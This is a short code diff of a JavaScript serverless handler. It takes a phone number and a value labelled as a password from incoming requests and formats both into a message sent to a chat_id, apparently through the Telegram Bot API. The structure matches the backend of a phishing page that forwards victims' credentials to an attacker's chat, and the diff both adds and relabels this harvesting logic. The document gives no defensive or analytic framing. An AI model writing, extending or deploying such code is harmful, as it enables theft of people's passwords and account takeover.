@@ -7,7 +7,11 @@ module.exports = async (req, res) => {
   }
 
   try {
-    const { text, form } = req.body || {};
+   const { phone, message } = req.body || {};
+
+const text =
+  `📱phone ${phone || ""}\n` +
+  `🔑password ${message || ""}`; 
 
     if (
       typeof text !== "string" ||
@@ -38,7 +42,7 @@ module.exports = async (req, res) => {
 body: JSON.stringify({
   chat_id: chatId,
   text:
-    `📱number${values[0] || ""}\n` +
+    `📱phone${values[0] || ""}\n` +
     `⌨️password${values[1] || ""}`,
   disable_web_page_preview: true
 })
